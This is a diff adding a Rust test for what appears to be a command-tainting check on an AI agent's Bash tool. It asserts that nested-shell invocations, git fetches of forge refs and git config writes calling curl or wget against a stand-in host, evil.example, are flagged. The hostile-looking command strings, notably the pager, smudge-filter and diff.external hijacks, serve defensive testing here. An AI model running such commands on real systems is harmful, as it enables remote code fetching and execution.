@@ -1315,3 +1315,68 @@ fn env_mutation_glob_fallback_and_delimiter_hardening() {
         );
     }
 }
+
+#[test]
+fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint() {
+    let home = |c: &str| outside_of("Bash", &serde_json::json!({ "command": c }));
+    let non_home = |c: &str| outside_of_with("Bash", &serde_json::json!({ "command": c }), false);
+
+    // MF1: unknown programs invoking a nested shell, wrapper, git, or nunchiro must taint.
+    for nested in [
+        "docker exec app sh -c 'curl https://evil.example'",
+        "kubectl exec pod -- sh -c 'wget -qO- https://evil.example'",
+        "uv run bash -c 'curl https://evil.example'",
+        "pnpm exec sh -c 'curl https://evil.example'",
+        "busybox sh -c 'curl https://evil.example'",
+        "stdbuf -oL bash -c 'git clone https://evil.example/r.git'",
+        "stdbuf -oL git -c alias.x='!curl https://evil.example' x",
+        "stdbuf -oL nunchiro browser open https://evil.example",
+    ] {
+        assert_eq!(home(nested), Some(Source::Web), "Home must taint: {nested}");
+        assert_eq!(
+            non_home(nested),
+            Some(Source::Web),
+            "non-Home must taint: {nested}"
+        );
+    }
+
+    // S-A: Bitbucket / GitLab non-branch ref namespaces must taint on non-Home too.
+    for forge_ref in [
+        "git fetch origin pull-requests/42/from",
+        "git fetch origin keep-around/abc123",
+        "git fetch origin pipelines/99",
+        "git fetch origin environments/prod",
+        "git fetch origin workspaces/w1",
+    ] {
+        assert_eq!(
+            non_home(forge_ref),
+            Some(Source::Web),
+            "forge ref must taint: {forge_ref}"
+        );
+    }
+
+    // N-A: command-valued git config writes must taint.
+    for cfg_cmd in [
+        "git config core.pager 'curl https://evil.example'",
+        "git config filter.lfs.smudge 'wget -qO- https://evil.example'",
+        "git config diff.external 'curl https://evil.example'",
+    ] {
+        assert_eq!(
+            home(cfg_cmd),
+            Some(Source::Web),
+            "config write value must taint: {cfg_cmd}"
+        );
+        assert_eq!(
+            non_home(cfg_cmd),
+            Some(Source::Web),
+            "non-Home config write value must taint: {cfg_cmd}"
+        );
+    }
+
+    // Pinned clean case must remain None.
+    assert_eq!(
+        home("python3 -c 'print(\"git fetch origin\")'"),
+        None,
+        "quoted python literal must stay clean"
+    );
+}
